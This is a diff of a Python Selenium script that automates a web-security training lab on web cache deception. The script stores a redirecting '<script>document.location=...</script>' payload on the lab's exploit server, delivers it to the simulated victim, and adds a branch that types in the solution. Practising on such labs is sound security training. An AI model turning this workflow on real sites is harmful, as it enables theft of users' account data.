@@ -1,6 +1,7 @@
 import re
 import sys
 import time
+import pyautogui
 
 from selenium import webdriver
 from selenium.webdriver.common.action_chains import ActionChains
@@ -27,10 +28,10 @@ def click_visibly(driver, element, label):
     print(f"Clicked: {label}")
 
 
-def main(lab_id=None, page_to_be_cached=None):
+def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
     if len(sys.argv) != 2 and not lab_id:
         print(f"Usage: python {sys.argv[0]} LAB_ID")
-        return 1
+        return 0
 
     if lab_id is None:
         lab_id = sys.argv[1].strip()
@@ -41,93 +42,138 @@ def main(lab_id=None, page_to_be_cached=None):
     url = f"https://{lab_id}.web-security-academy.net/"
     driver = webdriver.Chrome()
     driver.set_window_size(800, 600)
-    try:
-        driver.get(url)
-        print(f"Opened: {driver.current_url}")
-        print(f"Page title: {driver.title}")
-        lab_handle = driver.current_window_handle
-        go_to = WebDriverWait(driver, 10).until(
-            EC.element_to_be_clickable(
-                (
-                    By.XPATH,
-                    "//*[self::a or self::button or @role='button']"
-                    "[contains(normalize-space(.), 'Go to exploit server')]",
+    if exploit:
+        try:
+            driver.get(url)
+            print(f"Opened: {driver.current_url}")
+            print(f"Page title: {driver.title}")
+            lab_handle = driver.current_window_handle
+            go_to = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable(
+                    (
+                        By.XPATH,
+                        "//*[self::a or self::button or @role='button']"
+                        "[contains(normalize-space(.), 'Go to exploit server')]",
+                    )
                 )
             )
-        )
-        original_handles = set(driver.window_handles)
-        original_url = driver.current_url
-        click_visibly(driver, go_to, "Go to exploit server")
+            original_handles = set(driver.window_handles)
+            original_url = driver.current_url
+            click_visibly(driver, go_to, "Go to exploit server")
 
-        WebDriverWait(driver, 10).until(
-            lambda browser: (
-                browser.current_url != original_url
-                or set(browser.window_handles) != original_handles
-            )
-        )
-        new_handles = [
-            handle
-            for handle in driver.window_handles
-            if handle not in original_handles
-        ]
-        if new_handles:
-            driver.switch_to.window(new_handles[-1])
-
-        print(f"Exploit Server page: {driver.current_url}")
-
-        body_textarea = WebDriverWait(driver, 10).until(
-            EC.element_to_be_clickable(
-                (
-                    By.XPATH,
-                    "//label[normalize-space(.)='Body:' or normalize-space(.)='Body']"
-                    "/following::textarea[1]",
+            WebDriverWait(driver, 10).until(
+                lambda browser: (
+                    browser.current_url != original_url
+                    or set(browser.window_handles) != original_handles
                 )
             )
-        )
-        highlight_element(driver, body_textarea, "Body textarea")
-        ActionChains(driver).move_to_element(body_textarea).click().perform()
-        body_textarea.clear()
-        
-        body = f'<script>document.location={page_to_be_cached}</script>'
-        
-        body_textarea.send_keys(body)
-        print(f"Replaced the Body textarea contents with \'<script>document.location='{lab_id}.web-security-academy.net/my-account/wcd.js'</script>'.")
+            new_handles = [
+                handle
+                for handle in driver.window_handles
+                if handle not in original_handles
+            ]
+            if new_handles:
+                driver.switch_to.window(new_handles[-1])
 
-        time.sleep(3)  # Wait for the textarea to update before clicking the store button
+            print(f"Exploit Server page: {driver.current_url}")
 
-        submit_solution = WebDriverWait(driver, 10).until(
-            EC.element_to_be_clickable(
-                (
-                    By.XPATH,
-                    "//*[self::a or self::button or @role='button']"
-                    "[contains(normalize-space(.), 'Store')]",
+            body_textarea = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable(
+                    (
+                        By.XPATH,
+                        "//label[normalize-space(.)='Body:' or normalize-space(.)='Body']"
+                        "/following::textarea[1]",
+                    )
                 )
             )
-        )
-        click_visibly(driver, submit_solution, "Store")
+            highlight_element(driver, body_textarea, "Body textarea")
+            ActionChains(driver).move_to_element(body_textarea).click().perform()
+            body_textarea.clear()
+            
+            body = f'<script>document.location={page_to_be_cached}</script>'
+            
+            body_textarea.send_keys(body)
+            print(f"Replaced the Body textarea contents with \'<script>document.location='{lab_id}.web-security-academy.net/my-account/wcd.js'</script>'.")
 
-        time.sleep(3)  # Wait for the page to update after storing the exploit
+            time.sleep(3)  # Wait for the textarea to update before clicking the store button
 
-        submit_solution = WebDriverWait(driver, 10).until(
-            EC.element_to_be_clickable(
-                (
-                    By.XPATH,
-                    "//*[self::a or self::button or @role='button']"
-                    "[contains(normalize-space(.), 'Deliver exploit to victim')]",
+            ########. STORE BUTTON CLICKING ########
+            # submit_solution = WebDriverWait(driver, 10).until(
+            #     EC.element_to_be_clickable(
+            #         (
+            #             By.XPATH,
+            #             "//*[self::a or self::button or @role='button']"
+            #             "[contains(normalize-space(.), 'Store')]",
+            #         )
+            #     )
+            # )
+            # click_visibly(driver, submit_solution, "Store")
+
+            # time.sleep(3)  # Wait for the page to update after storing the exploit
+
+            ########. DELIVER BUTTON CLICKING ########
+            submit_solution = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable(
+                    (
+                        By.XPATH,
+                        "//*[self::a or self::button or @role='button']"
+                        "[contains(normalize-space(.), 'Deliver exploit to victim')]",
+                    )
                 )
             )
-        )
-        click_visibly(driver, submit_solution, "Deliver exploit to victim")
+            click_visibly(driver, submit_solution, "Deliver exploit to victim")
 
-        print("exploit delivered to victim at time: ", time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()))
+            print("exploit delivered to victim at time: ", time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()))
 
-        print("closing the browser in 5 seconds...")
-        # time.sleep(5)
-    finally:
-        driver.quit()
+            print("closing the browser in 1 seconds...")
+            time.sleep(1)
+        finally:
+            driver.quit()
+    
+    else:
+        if not soluzione or soluzione.strip() == "":
+            print("No solution provided for submission.")
+            return 0
+        try:
+            driver.get(url)
+            print(f"Opened: {driver.current_url}")
+            print(f"Page title: {driver.title}")
+            time.sleep(3)  # Wait for the page to load
+
+            go_to = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable(
+                    (
+                        By.XPATH,
+                        "//*[self::a or self::button or @role='button']"
+                        "[contains(normalize-space(.), 'Submit solution')]",
+                    )
+                )
+            )
+
+            original_handles = set(driver.window_handles)
+            original_url = driver.current_url
+            click_visibly(driver, go_to, "Submit solution")
+
+            alert = WebDriverWait(driver, 10).until(EC.alert_is_present())
+            print(f"Testo dell'alert: {alert.text}")
+
+            time.sleep(2)  
+            pyautogui.write(soluzione, interval=0.05)
+
+            time.sleep(1.5)  
+
+            pyautogui.press("enter")
+
+            time.sleep(4)
+
+        finally:
+            driver.quit()
 
     return 1
 
 
+        
+
+
 if __name__ == "__main__":
-    sys.exit(main())
+    sys.exit(main(exploit=False))
